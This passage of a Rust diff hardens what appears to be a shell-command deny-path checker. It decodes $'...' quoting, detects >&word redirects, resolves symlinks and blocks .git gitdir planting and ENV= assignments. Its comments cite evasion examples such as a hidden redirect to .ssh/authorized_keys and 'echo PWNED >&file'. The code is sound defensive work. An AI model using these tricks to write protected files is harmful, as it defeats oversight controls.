+                        if pc == '\'' {
+                            p_single = false;
+                        }
+                        out.push(pc);
+                        i += 1;
+                        continue;
+                    }
+                    if pc == '\\' && i + 1 < chars.len() && backslash_escape {
+                        if let Some(cont_len) = backslash_newline_len(&chars, i) {
+                            changed = true;
+                            i += cont_len;
+                            continue;
+                        }
+                        out.push(pc);
+                        out.push(chars[i + 1].1);
+                        i += 2;
+                        continue;
+                    }
+                    if p_double {
+                        if pc == '"' {
+                            p_double = false;
+                        }
+                        out.push(pc);
+                        i += 1;
+                        continue;
+                    }
+                    if pc == '\'' {
+                        p_single = true;
+                        out.push(pc);
+                        i += 1;
+                        continue;
+                    }
+                    if pc == '"' {
+                        p_double = true;
+                        out.push(pc);
+                        i += 1;
+                        continue;
+                    }
+                    if pc == '$' {
+                        let mut next = i + 1;
+                        if backslash_escape {
+                            while let Some(cont_len) = backslash_newline_len(&chars, next) {
+                                next += cont_len;
+                            }
+                        }
+                        if next < chars.len() && chars[next].1 == '\'' {
+                            let (decoded, next_i) =
+                                parse_ansi_c_dollar_single_quote(&chars, next + 1)?;
+                            out.push_str(&quote_decoded_shell_literal(&decoded));
+                            changed = true;
+                            i = next_i;
+                            continue;
+                        }
+                        if next < chars.len() && chars[next].1 == '"' {
+                            let (decoded, next_i) =
+                                parse_locale_dollar_double_quote(&chars, next + 1)?;
+                            out.push_str(&quote_decoded_shell_literal(&decoded));
+                            changed = true;
+                            i = next_i;
+                            continue;
+                        }
+                    }
+                    if pc == '{' {
+                        depth += 1;
+                    } else if pc == '}' {
+                        depth -= 1;
+                    }
+                    out.push(pc);
+                    i += 1;
+                }
+                continue;
+            }
+            if c == '"' {
+                in_double = false;
+            }
+            out.push(c);
+            i += 1;
+            continue;
+        }
+
+        // Shell comment from word-initial `#` to newline (check emitted `out`
+        // so `foo\<newline>#bar` stays one word instead of starting a comment).
+        if c == '#'
+            && out.chars().last().is_none_or(|prev| {
+                prev.is_whitespace() || matches!(prev, ';' | '&' | '|' | '(' | ')' | '\n')
+            })
+        {
+            while i < chars.len() && chars[i].1 != '\n' {
+                out.push(chars[i].1);
+                i += 1;
+            }
+            continue;
+        }
+
+        if c == '\\' && i + 1 < chars.len() && backslash_escape {
+            if let Some(cont_len) = backslash_newline_len(&chars, i) {
+                // Fold unquoted `\<newline>` (`\\\n` or `\\\r\n`) line
+                // continuation before quote/redirect/operand recognition,
+                // matching bash.
+                changed = true;
+                i += cont_len;
+                continue;
+            }
+            out.push(c);
+            out.push(chars[i + 1].1);
+            i += 2;
+            continue;
+        }
+        if c == '\'' {
+            in_single = true;
+            out.push(c);
+            i += 1;
+            continue;
+        }
+        if c == '"' {
+            in_double = true;
+            out.push(c);
+            i += 1;
+            continue;
+        }
+        if c == '$' {
+            // Skip any unquoted `\<newline>` continuations between `$` and an
+            // opening `'` or `"` (e.g. `$\<newline>'.ssh/authorized_keys'`).
+            let mut next = i + 1;
+            if backslash_escape {
+                while let Some(cont_len) = backslash_newline_len(&chars, next) {
+                    next += cont_len;
+                }
+            }
+            if next < chars.len() && chars[next].1 == '\'' {
+                let (decoded, next_i) = parse_ansi_c_dollar_single_quote(&chars, next + 1)?;
+                out.push_str(&quote_decoded_shell_literal(&decoded));
+                changed = true;
+                i = next_i;
+                continue;
+            }
+            if next < chars.len() && chars[next].1 == '"' {
+                let (decoded, next_i) = parse_locale_dollar_double_quote(&chars, next + 1)?;
+                out.push_str(&quote_decoded_shell_literal(&decoded));
+                changed = true;
+                i = next_i;
+                continue;
+            }
+        }
+        out.push(c);
+        i += 1;
+    }
+
+    if changed {
+        Ok(std::borrow::Cow::Owned(out))
+    } else {
+        Ok(std::borrow::Cow::Borrowed(cmd))
+    }
+}
+
+fn is_denied_env_assignment_token(tok: &str) -> bool {
+    let Some((name, val)) = tok.split_once('=') else {
+        return false;
+    };
+    let name = name.trim();
+    if DENIED_ENV_VARS
+        .iter()
+        .any(|denied| name.eq_ignore_ascii_case(denied))
+    {
+        return true;
+    }
+    if name.eq_ignore_ascii_case("ENV") {
+        let val = val.trim();
+        if val.contains('/')
+            || val.starts_with('~')
+            || [".sh", ".bash", ".zsh", ".ksh", ".ash"]
+                .iter()
+                .any(|ext| val.to_ascii_lowercase().ends_with(ext))
+        {
+            return true;
+        }
+    }
+    false
+}
+
 /// Extract the file targets of output redirections (`>`, `>>`) from a shell
-/// command. `>` inside single/double quotes is ignored, as is descriptor
-/// duplication that writes no file (`2>&1`, `>&2`) and process substitution
-/// (`>(...)`). Fd-qualified redirects that DO write a file (`2> err.log`,
-/// `&> all.log`, `>| clobbered`) are included, quotes around the target are
-/// stripped. Input redirects (`<`) and here-docs (`<<`) are not writes and
-/// are ignored.
+/// command. ANSI-C `$'...'` and locale `$"..."` quotes are decoded first; `>`
+/// inside single/double quotes, descriptor duplication (`2>&1`), and process
+/// substitution (`>(...)`) are ignored.
 pub fn shell_output_redirect_targets(cmd: &str) -> Vec<String> {
     let (stripped_cmd, _) = strip_non_shell_heredoc_bodies(cmd);
-    let chars: Vec<char> = stripped_cmd.chars().collect();
+    let decoded_cmd = decode_shell_dollar_quotes(stripped_cmd.as_ref())
+        .unwrap_or_else(|_| std::borrow::Cow::Borrowed(stripped_cmd.as_ref()));
+    let chars: Vec<char> = decoded_cmd.chars().collect();
     let mut targets = Vec::new();
     let mut in_single = false;
     let mut in_double = false;
@@ -5881,19 +6957,45 @@ pub fn shell_output_redirect_targets(cmd: &str) -> Vec<String> {
             continue;
         }
 
-        // A `>` outside quotes. Consume the operator: `>`, `>>`, then an
-        // optional `|` (`>|` noclobber override still writes a file).
+        // A `>` outside quotes. Consume the operator: `>`, `>>`, `>|`, or
+        // bash `>&word` (which redirects stdout+stderr to a file whenever `>`
+        // is NOT preceded by an IO_NUMBER fd and `word` is not digits / `-`).
         let mut j = i + 1;
-        if j < chars.len() && chars[j] == '>' {
+        let is_append = j < chars.len() && chars[j] == '>';
+        if is_append {
             j += 1;
         }
-        // Descriptor duplication (`>&1`, `>>&2`) and process substitution
-        // (`>(...)`) write no file.
-        if j < chars.len() && (chars[j] == '&' || chars[j] == '(') {
+        // Process substitution (`>(...)`) and invalid `>>&` write no file.
+        if j < chars.len() && (chars[j] == '(' || (is_append && chars[j] == '&')) {
             i = j + 1;
             continue;
         }
-        if j < chars.len() && chars[j] == '|' {
+        let mut is_amp_redirect = false;
+        if !is_append && j < chars.len() && chars[j] == '&' {
+            // Check whether `>` is preceded by a standalone IO_NUMBER token
+            // (all ASCII digits back to start / whitespace / shell metachar).
+            // `2>&1` and `2>&file` have an IO_NUMBER and never open a file;
+            // `echo PWNED >&file` and `echo foo1>&file` do NOT have an
+            // IO_NUMBER, so `>&word` writes to `word` unless `word` is digits
+            // or `-` (fd duplication/close).
+            let preceded_by_io_number = if i > 0 && chars[i - 1].is_ascii_digit() {
+                let mut k = i - 1;
+                while k > 0 && chars[k - 1].is_ascii_digit() {
+                    k -= 1;
+                }
+                k == 0
+                    || chars[k - 1].is_whitespace()
+                    || matches!(chars[k - 1], ';' | '|' | '&' | '<' | '>' | '(' | ')')
+            } else {
+                false
+            };
+            if preceded_by_io_number {
+                i = j + 1;
+                continue;
+            }
+            is_amp_redirect = true;
+            j += 1;
+        } else if j < chars.len() && chars[j] == '|' {
             j += 1;
         }
         while j < chars.len() && chars[j].is_whitespace() {
@@ -5933,9 +7035,18 @@ pub fn shell_output_redirect_targets(cmd: &str) -> Vec<String> {
             token.push(t);
             j += 1;
         }
-        // A token still starting with `&` (`foo>&2` without whitespace) is
-        // descriptor duplication, not a file.
-        if !token.is_empty() && !token.starts_with('&') {
+        if is_amp_redirect {
+            // `>&2`, `>&-`, and `>&2-` are descriptor duplication/close; any
+            // other word redirects stdout+stderr to that file in bash.
+            let is_fd_dup = token == "-"
+                || (!token.is_empty() && token.bytes().all(|b| b.is_ascii_digit()))
+                || (token.len() >= 2
+                    && token.ends_with('-')
+                    && token[..token.len() - 1].bytes().all(|b| b.is_ascii_digit()));
+            if !token.is_empty() && !is_fd_dup {
+                targets.push(token);
+            }
+        } else if !token.is_empty() && !token.starts_with('&') {
             targets.push(token);
         }
         i = j.max(i + 1);
@@ -5943,18 +7054,95 @@ pub fn shell_output_redirect_targets(cmd: &str) -> Vec<String> {
     targets
 }
 
-/// Match a shell output-redirect target against the configured `denied_paths`
-/// globs, mirroring `PathValidator`'s matching: full-path glob match on both
-/// the raw target and the working-dir-resolved form, plus basename matching
-/// for filename-only patterns (e.g. `.env`). Resolution is lexical only (no
-/// filesystem access), so prospective output paths work. Returns the matched
-/// pattern, or `None` when the target is not denied.
-///
-/// Matching is separator-agnostic: both `/` and `\` are treated as path
-/// separators and drive-letter prefixes (`C:\...`, `C:/...`) count as
-/// absolute, so Windows-shaped targets resolve and match identically on every
-/// host OS. Relying on `std::path::Path` alone would only recognize the HOST
-/// separator and let `echo x > C:\work\.env` slip past a `.env` deny glob.
+/// Resolve an output-redirect or shell path target against existing filesystem
+/// state without hanging on FIFOs (`O_NOFOLLOW | O_NONBLOCK`). When the final
+/// component is a symlink, returns BOTH the symlink's immediate target and its
+/// canonical destination so neither side can hide a denied file; when the
+/// target does not yet exist, resolves its deepest existing ancestor via
+/// no-follow descriptor resolution and joins the lexical suffix.
+fn resolve_redirect_target_on_disk(target: &str, working_dir: &std::path::Path) -> Vec<String> {
+    let expanded = expand_home_token(target).unwrap_or_else(|| target.to_string());
+    let target_path = std::path::Path::new(&expanded);
+    let anchored = if target_path.is_absolute() {
+        target_path.to_path_buf()
+    } else {
+        working_dir.join(target_path)
+    };
+
+    let mut out = Vec::new();
+    let to_fwd = |p: &std::path::Path| -> String {
+        let s = p.to_string_lossy();
+        let s = s.strip_prefix(r"\\?\").unwrap_or(&s);
+        s.replace('\\', "/")
+    };
+
+    if let Ok(real) = crate::safety::path_validator::open_nofollow_and_resolve(&anchored) {
+        out.push(to_fwd(&real));
+    }
+
+    if std::fs::symlink_metadata(&anchored).is_ok_and(|m| m.file_type().is_symlink()) {
+        if let Ok(link_target) = std::fs::read_link(&anchored) {
+            let joined = if link_target.is_absolute() {
+                link_target
+            } else {
+                anchored
+                    .parent()
+                    .unwrap_or_else(|| std::path::Path::new("/"))
+                    .join(link_target)
+            };
+            out.push(to_fwd(&joined));
+        }
+        if let Ok(canon) = anchored.canonicalize() {
+            out.push(to_fwd(&canon));
+        }
+    } else {
+        for ancestor in anchored.ancestors().take(128) {
+            let resolved_anc = crate::safety::path_validator::open_nofollow_and_resolve(ancestor)
+                .or_else(|_| ancestor.canonicalize());
+            if let Ok(real_anc) = resolved_anc {
+                if let Ok(suffix) = anchored.strip_prefix(ancestor) {
+                    let suffix_str = suffix.to_string_lossy();
+                    let combined = resolve_redirect_target_lexical(&suffix_str, &real_anc);
+                    out.push(combined);
+                }
+                break;
+            }
+        }
+    }
+
+    out
+}
+
+/// Like [`redirect_target_matches_denied`], plus write-only refusal of any
+/// target whose final component folds to `.git` (preventing `echo "gitdir: ..." > .git`
+/// or `> .GIT` or `tee .GIT` from planting a gitdir pointer file).
+pub(super) fn write_target_matches_denied(
+    target: &str,
+    working_dir: &std::path::Path,
+    denied_paths: &[String],
+) -> Option<String> {
+    if let Some(pat) = redirect_target_matches_denied(target, working_dir, denied_paths) {
+        return Some(pat);
+    }
+    let resolved = resolve_redirect_target_lexical(target, working_dir);
+    let mut candidates = vec![resolved, target.replace('\\', "/")];
+    candidates.extend(resolve_redirect_target_on_disk(target, working_dir));
+    for cand in &candidates {
+        let base = cand
+            .trim_end_matches('/')
+            .rsplit('/')
+            .next()
+            .unwrap_or(cand);
+        if base.eq_ignore_ascii_case(".git") {
+            return Some("**/.git".to_string());
+        }
+    }
+    None
+}
+
+/// Match a shell output-redirect or path target case-insensitively against
+/// `denied_paths`, checking lexical forms as well as no-follow descriptor and
+/// symlink-resolved paths when targets or ancestors exist on disk.
 pub(super) fn redirect_target_matches_denied(
     target: &str,
     working_dir: &std::path::Path,
@@ -5965,21 +7153,30 @@ pub(super) fn redirect_target_matches_denied(
     }
     let resolved = resolve_redirect_target_lexical(target, working_dir);
     let raw_glob = target.trim_start_matches("./").replace('\\', "/");
+    let mut candidates = vec![resolved, raw_glob];
+    for disk_cand in resolve_redirect_target_on_disk(target, working_dir) {
+        if !candidates.contains(&disk_cand) {
+            candidates.push(disk_cand);
+        }
+    }
+    let deny_opts = super::DENIED_GLOB_MATCH_OPTIONS;
 
     for pattern in denied_paths {
         let compiled = match glob::Pattern::new(&super::to_glob_form(pattern)) {
             Ok(p) => p,
             Err(_) => continue,
         };
-        if compiled.matches(&resolved) || compiled.matches(&raw_glob) {
-            return Some(pattern.clone());
-        }
-        // Filename-only patterns (no separator, e.g. ".env") also match by
-        // basename; the basename is taken across both separator kinds.
-        if !pattern.contains('/') && !pattern.contains('\\') {
-            let base = resolved.rsplit('/').next().unwrap_or(resolved.as_str());
-            if !base.is_empty() && compiled.matches(base) {
+        for cand in &candidates {
+            if compiled.matches_with(cand, deny_opts) {
                 return Some(pattern.clone());
+            }
+            // Filename-only patterns (no separator, e.g. ".env") also match by
+            // basename; the basename is taken across both separator kinds.
+            if !pattern.contains('/') && !pattern.contains('\\') {
+                let base = cand.rsplit('/').next().unwrap_or(cand.as_str());
+                if !base.is_empty() && compiled.matches_with(base, deny_opts) {
+                    return Some(pattern.clone());
+                }
             }
         }
     }
